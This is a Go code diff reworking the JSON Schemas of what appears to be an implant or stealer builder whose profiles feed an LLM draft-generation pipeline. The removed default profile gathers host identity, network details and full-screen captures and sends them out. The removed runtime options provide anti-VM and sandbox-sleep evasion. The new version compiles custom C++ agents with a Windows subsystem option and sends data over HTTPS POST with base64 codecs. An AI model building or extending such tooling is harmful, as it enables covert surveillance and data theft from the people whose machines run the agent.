@@ -6,16 +6,13 @@ import (
 )
 
 // SchemaForKind returns the Draft 2020-12 JSON Schema for a versioned
-// declarative resource kind. The same schema is consumed by the frontend
-// renderer/validator and the LLM draft generation pipeline.
-func SchemaForKind(kind string, c *Catalog) (json.RawMessage, error) {
-	if c == nil {
-		c = NewCatalog()
-	}
+// resource kind. The same schema is consumed by the frontend renderer/validator
+// and the LLM draft generation pipeline.
+func SchemaForKind(kind string) (json.RawMessage, error) {
 	var schema map[string]any
 	switch kind {
 	case KindBehavior:
-		schema = behaviorSchema(c)
+		schema = behaviorSchema()
 	case KindTransport:
 		schema = transportSchema()
 	case KindPackaging:
@@ -38,84 +35,53 @@ func schemaBase(kind, title string) map[string]any {
 	}
 }
 
-func conditionDefs() map[string]any {
-	return map[string]any{
-		"condition": map[string]any{
-			"type":                 "object",
-			"additionalProperties": false,
-			"required":             []any{"op"},
-			"properties": map[string]any{
-				"op": map[string]any{"type": "string", "enum": []any{"and", "or", "not", "eq", "neq", "contains", "regex", "gt", "gte", "lt", "lte", "exists"}},
-				"lhs": map[string]any{
-					"type":                 "object",
-					"additionalProperties": false,
-					"properties": map[string]any{
-						"field":   map[string]any{"type": "string", "minLength": 1},
-						"literal": map[string]any{},
-					},
-				},
-				"rhs":              map[string]any{},
-				"case_insensitive": map[string]any{"type": "boolean"},
-				"nodes":            map[string]any{"type": "array", "items": map[string]any{"$ref": "#/$defs/condition"}},
-			},
-		},
-	}
-}
+const DefaultCustomSource = `#include "agent_runtime.h"
 
-func behaviorSchema(c *Catalog) map[string]any {
-	moduleTypes := make([]any, 0, 16)
-	for _, m := range c.StaticModules() {
-		moduleTypes = append(moduleTypes, m.ID)
-	}
-	actionTypes := make([]any, 0, 16)
-	for _, a := range c.Actions() {
-		actionTypes = append(actionTypes, a.Type)
-	}
+int main() {
+    if (!agentrt::load_config()) return 11;
+    // Read injected endpoint/transport from agentrt::config() and emit telemetry via agentrt::Sink.
+    return 0;
+}
+`
+
+func behaviorSchema() map[string]any {
 	s := schemaBase(KindBehavior, "BehaviorProfile v4")
-	s["$defs"] = conditionDefs()
-	s["required"] = []any{"schema_version", "modules", "actions"}
+	s["required"] = []any{"schema_version", "custom_source"}
+	presetKeys := CompilePresetKeys()
+	presetEnum := make([]any, 0, len(presetKeys))
+	for _, k := range presetKeys {
+		presetEnum = append(presetEnum, k)
+	}
 	s["properties"] = map[string]any{
 		"schema_version": map[string]any{"type": "integer", "const": 4},
-		"modules": map[string]any{
-			"type": "array",
-			"items": map[string]any{
-				"type":                 "object",
-				"additionalProperties": false,
-				"required":             []any{"id", "type"},
-				"properties": map[string]any{
-					"id":     map[string]any{"type": "string", "pattern": "^[A-Za-z_][A-Za-z0-9_]*$"},
-					"type":   map[string]any{"type": "string", "enum": moduleTypes},
-					"params": map[string]any{"type": "object"},
-					"fields": map[string]any{"type": "array", "items": map[string]any{"type": "string"}},
-				},
-			},
-		},
-		"actions": map[string]any{
-			"type": "array",
-			"items": map[string]any{
-				"type":                 "object",
-				"additionalProperties": false,
-				"required":             []any{"type"},
-				"properties": map[string]any{
-					"type":     map[string]any{"type": "string", "enum": actionTypes},
-					"params":   map[string]any{"type": "object"},
-					"when":     map[string]any{"$ref": "#/$defs/condition"},
-					"on_error": map[string]any{"type": "string", "enum": []any{"abort", "continue"}},
-				},
-			},
-		},
-		"runtime": map[string]any{
+		"custom_source":  map[string]any{"type": "string", "minLength": 1},
+		"compile": map[string]any{
 			"type":                 "object",
 			"additionalProperties": false,
 			"properties": map[string]any{
-				"anti_vm":               map[string]any{"type": "boolean"},
-				"sandbox_sleep_sec":     map[string]any{"type": "integer", "minimum": 0, "maximum": 3600},
-				"wait_for_desktop":      map[string]any{"type": "boolean"},
-				"execution_timeout_sec": map[string]any{"type": "integer", "minimum": 0, "maximum": 86400},
+				"std":          map[string]any{"type": "string", "enum": []any{"c++17", "gnu++17", "c++20", "gnu++20"}},
+				"optimization": map[string]any{"type": "string", "enum": []any{"O0", "O1", "O2", "O3", "Os"}},
+				"subsystem":    map[string]any{"type": "string", "enum": []any{"windows", "console"}},
+				"defines":      map[string]any{"type": "array", "maxItems": 64, "items": map[string]any{"type": "string", "maxLength": 192}},
+				"include_dirs": map[string]any{"type": "array", "maxItems": 32, "items": map[string]any{"type": "string", "minLength": 1, "maxLength": 200}},
+				"libraries":    map[string]any{"type": "array", "maxItems": 64, "items": map[string]any{"type": "string", "pattern": `^[A-Za-z0-9_][A-Za-z0-9_+-]{0,63}$`}},
+				"flags_preset": map[string]any{"type": "array", "maxItems": 16, "items": map[string]any{"type": "string", "enum": presetEnum}},
 			},
 		},
-		"source_mode":   map[string]any{"type": "string", "enum": []any{"declarative", "custom"}},
-		"custom_source": map[string]any{"type": "string"},
+		"files": map[string]any{
+			"type":     "array",
+			"maxItems": MaxWorkspaceFiles,
+			"items": map[string]any{
+				"type":                 "object",
+				"additionalProperties": false,
+				"required":             []any{"path"},
+				"properties": map[string]any{
+					"path":           map[string]any{"type": "string", "minLength": 1, "maxLength": MaxWorkspacePathLen, "pattern": `^[^/\\:*?"<>|\x00-\x1f][^\\:*?"<>|\x00-\x1f]{0,199}$`},
+					"content":        map[string]any{"type": "string"},
+					"content_base64": map[string]any{"type": "string"},
+				},
+			},
+		},
 	}
 	return s
 }
@@ -128,7 +94,7 @@ func transportSchema() map[string]any {
 		"builtin":        map[string]any{"type": "boolean"},
 		"transport":      map[string]any{"type": "string", "enum": []any{"https_post"}},
 		"method":         map[string]any{"type": "string", "enum": []any{"POST", "PUT"}},
-		"path":           map[string]any{"type": "string", "pattern": "^/"},
+		"path":           map[string]any{"type": "string", "pattern": "^/[^?#\\s]*$"},
 		"headers":        map[string]any{"type": "object", "additionalProperties": map[string]any{"type": "string"}},
 		"user_agent":     map[string]any{"type": "string"},
 		"codec":          map[string]any{"type": "string", "enum": []any{"raw", "json_b64", "form_b64"}},
@@ -265,25 +231,9 @@ func recipeSchema() map[string]any {
 	return s
 }
 
-// DefaultsResponse builds the example profiles served by /builder/defaults.
+// DefaultProfiles builds the example profiles served by /builder/defaults.
 func DefaultProfiles() (BehaviorProfile, PackagingProfile) {
-	behavior := BehaviorProfile{
-		SchemaVersion: SchemaVersion,
-		Modules: []ModuleInstance{
-			{ID: "identity", Type: "system.identity", Fields: []string{"hostname", "username", "domain", "machine_id"}},
-			{ID: "os", Type: "system.os", Fields: []string{"os_version", "os_major", "os_build", "uptime_seconds"}},
-			{ID: "network", Type: "system.network", Fields: []string{"mac_addresses", "internal_ips"}},
-			{ID: "screen", Type: "screen.capture", Params: json.RawMessage(`{"format":"jpeg","quality":75,"monitors":"all"}`)},
-		},
-		Actions: []ActionStep{
-			{Type: "wait", Params: json.RawMessage(`{"ms":1000}`)},
-			{Type: "collect", Params: json.RawMessage(`{"instances":["identity","os","network"]}`)},
-			{Type: "collect", Params: json.RawMessage(`{"instances":["screen"]}`)},
-			{Type: "send", Params: json.RawMessage(`{"what":"both"}`)},
-			{Type: "exit", Params: json.RawMessage(`{"code":0}`)},
-		},
-		Runtime: RuntimeOptions{},
-	}
+	behavior := BehaviorProfile{SchemaVersion: SchemaVersion, CustomSource: DefaultCustomSource}
 	packaging := PackagingProfile{
 		SchemaVersion: SchemaVersion,
 		Delivery: DeliveryProfileConfig{
